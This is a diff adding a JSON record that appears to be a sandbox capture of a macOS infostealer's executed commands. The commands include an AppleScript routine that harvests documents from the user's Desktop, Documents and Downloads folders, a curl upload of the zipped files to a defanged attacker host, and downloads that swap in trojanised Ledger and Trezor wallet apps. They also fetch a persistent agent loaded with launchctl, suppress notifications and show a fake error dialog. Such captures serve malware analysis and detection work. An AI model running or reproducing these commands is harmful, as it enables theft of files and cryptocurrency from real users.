@@ -1,0 +1,37 @@
+{
+ "system": [
+  "killall Terminal 2>/dev/null"
+ ],
+ "popen": [
+  "system_profiler SPSoftwareDataType SPHardwareDataType SPDisplaysDataType 2>/dev/null",
+  "dscl . -authonly 'victim' '' 2>/dev/null",
+  "osascript -e 'on mkdir(someItem)\n\ttry\n\t\tset filePosixPath to quoted form of (POSIX path of someItem)\n\t\tdo shell script \"mkdir -p \" & filePosixPath\n\tend try\nend mkdir\n\non filegrabber(outputDirectory, extensionsList, maxFilesSize)\n\ttry\n\t\tset destinationFolderPath to POSIX file outputDirectory\n\t\tmkdir(destinationFolderPath)\n\t\tset bankSize to 0\n\t\tset fileCounter to 1\n\t\t\n\t\ttell application \"Finder\"\n\t\t\ttry\n\t\t\t\tset desktopFiles to every file of desktop\n\t\t\t\tset documentsFiles to every file of folder \"Documents\" of (path to home folder)\n\t\t\t\tset downloadsFiles to every file of folder \"Downloads\" of (path to home folder)\n\t\t\t\t\n\t\t\t\trepeat with aFile in (desktopFiles & documentsFiles & downloadsFiles)\n\t\t\t\t\tset fileExtension to name extension of aFile\n\t\t\t\t\tif fileExtension is in extensionsList then\n\t\t\t\t\t\tset filesize to size of aFile\n\t\t\t\t\t\tif (bankSize + filesize) < maxFilesSize then\n\t\t\t\t\t\t\ttry\n\t\t\t\t\t\t\t\tset newFileName to (fileCounter as string) & \".\" & fileExtension\n\t\t\t\t\t\t\t\tduplicate aFile to folder destinationFolderPath with replacing\n\t\t\t\t\t\t\t\tset destFolderAlias to destinationFolderPath as alias\n\t\t\t\t\t\t\t\ttell application \"Finder\"\n\t\t\t\t\t\t\t\t\tset copiedFiles to every file of folder destFolderAlias\n\t\t\t\t\t\t\t\t\tset lastCopiedFile to item -1 of copiedFiles\n\t\t\t\t\t\t\t\t\tset name of lastCopiedFile to newFileName\n\t\t\t\t\t\t\t\tend tell\n\t\t\t\t\t\t\t\t\n\t\t\t\t\t\t\t\tset bankSize to bankSize + filesize\n\t\t\t\t\t\t\t\tset fileCounter to fileCounter + 1\n\t\t\t\t\t\t\tend try\n\t\t\t\t\t\telse\n\t\t\t\t\t\t\texit repeat\n\t\t\t\t\t\tend if\n\t\t\t\t\tend if\n\t\t\t\tend repeat\n\t\t\tend try\n\t\tend tell\n\tend try\nend filegrabber\n\nfilegrabber(\"User Files\", {\"pdf\", \"txt\", \"rtf\"}, 256 * 1024 * 1024)' 2>/dev/null",
+  "ditto -c -k --sequesterRsrc '88888888888888888888888888888888' '.zip' 2>/dev/null",
+  "curl --fail -X POST hxxps://fewfwfwfwfwf[.]info/api/reports/upload -F \"user_id=134\" -F \"build_tag=Dezuboh\" -F \"report_file=@.zip\" 2>/dev/null",
+  "curl --fail --output 'ledger-wallet.zip' 'hxxps://fewfwfwfwfwf[.]info/api/download/app-bundle?name=ledger-wallet&user_id=134&arch=x86_64' 2>/dev/null",
+  "xattr -c 'ledger-wallet.zip' 2>/dev/null",
+  "killall -9 'Ledger Live' 2>/dev/null",
+  "ditto -x -k 'ledger-wallet.zip' /Applications 2>/dev/null",
+  "curl --fail --output 'ledger-wallet.zip' 'hxxps://fewfwfwfwfwf[.]info/api/download/app-bundle?name=ledger-wallet&user_id=134&arch=x86_64' 2>/dev/null",
+  "xattr -c 'ledger-wallet.zip' 2>/dev/null",
+  "killall -9 'Ledger Wallet' 2>/dev/null",
+  "ditto -x -k 'ledger-wallet.zip' /Applications 2>/dev/null",
+  "curl --fail --output 'trezor-suite.zip' 'hxxps://fewfwfwfwfwf[.]info/api/download/app-bundle?name=trezor-suite&user_id=134&arch=x86_64' 2>/dev/null",
+  "xattr -c 'trezor-suite.zip' 2>/dev/null",
+  "killall -9 'Trezor Suite' 2>/dev/null",
+  "ditto -x -k 'trezor-suite.zip' /Applications 2>/dev/null",
+  "curl --fail --output '.agnt' 'hxxps://fewfwfwfwfwf[.]info/api/agent/download' 2>/dev/null",
+  "xattr -c '.agnt' 2>/dev/null",
+  "chmod +x '.agnt' 2>/dev/null",
+  "defaults -currentHost write ~/Library/Preferences/ByHost/com.apple.notificationcenterui doNotDisturb -boolean true 2>/dev/null",
+  "killall NotificationCenter 2>/dev/null",
+  "launchctl load com.hlpr.agent.plist 2>/dev/null",
+  "osascript -e 'display dialog \"Your Mac does not support  application. Try reinstalling or downloading version for your  system.\" with title \"System  Preferences\" with icon 0 buttons {\"\u00d0\u009e\u00d0\u009a\"}' 2>/dev/null"
+ ],
+ "files_written": [],
+ "osascript": [
+  "osascript -e 'on mkdir(someItem)\n\ttry\n\t\tset filePosixPath to quoted form of (POSIX path of someItem)\n\t\tdo shell script \"mkdir -p \" & filePosixPath\n\tend try\nend mkdir\n\non filegrabber(outputDirectory, extensionsList, maxFilesSize)\n\ttry\n\t\tset destinationFolderPath to POSIX file outputDirectory\n\t\tmkdir(destinationFolderPath)\n\t\tset bankSize to 0\n\t\tset fileCounter to 1\n\t\t\n\t\ttell application \"Finder\"\n\t\t\ttry\n\t\t\t\tset desktopFiles to every file of desktop\n\t\t\t\tset documentsFiles to every file of folder \"Documents\" of (path to home folder)\n\t\t\t\tset downloadsFiles to every file of folder \"Downloads\" of (path to home folder)\n\t\t\t\t\n\t\t\t\trepeat with aFile in (desktopFiles & documentsFiles & downloadsFiles)\n\t\t\t\t\tset fileExtension to name extension of aFile\n\t\t\t\t\tif fileExtension is in extensionsList then\n\t\t\t\t\t\tset filesize to size of aFile\n\t\t\t\t\t\tif (bankSize + filesize) < maxFilesSize then\n\t\t\t\t\t\t\ttry\n\t\t\t\t\t\t\t\tset newFileName to (fileCounter as string) & \".\" & fileExtension\n\t\t\t\t\t\t\t\tduplicate aFile to folder destinationFolderPath with replacing\n\t\t\t\t\t\t\t\tset destFolderAlias to destinationFolderPath as alias\n\t\t\t\t\t\t\t\ttell application \"Finder\"\n\t\t\t\t\t\t\t\t\tset copiedFiles to every file of folder destFolderAlias\n\t\t\t\t\t\t\t\t\tset lastCopiedFile to item -1 of copiedFiles\n\t\t\t\t\t\t\t\t\tset name of lastCopiedFile to newFileName\n\t\t\t\t\t\t\t\tend tell\n\t\t\t\t\t\t\t\t\n\t\t\t\t\t\t\t\tset bankSize to bankSize + filesize\n\t\t\t\t\t\t\t\tset fileCounter to fileCounter + 1\n\t\t\t\t\t\t\tend try\n\t\t\t\t\t\telse\n\t\t\t\t\t\t\texit repeat\n\t\t\t\t\t\tend if\n\t\t\t\t\tend if\n\t\t\t\tend repeat\n\t\t\tend try\n\t\tend tell\n\tend try\nend filegrabber\n\nfilegrabber(\"User Files\", {\"pdf\", \"txt\", \"rtf\"}, 256 * 1024 * 1024)' 2>/dev/null",
+  "osascript -e 'display dialog \"Your Mac does not support  application. Try reinstalling or downloading version for your  system.\" with title \"System  Preferences\" with icon 0 buttons {\"\u00d0\u009e\u00d0\u009a\"}' 2>/dev/null"
+ ],
+ "throws": []
+}
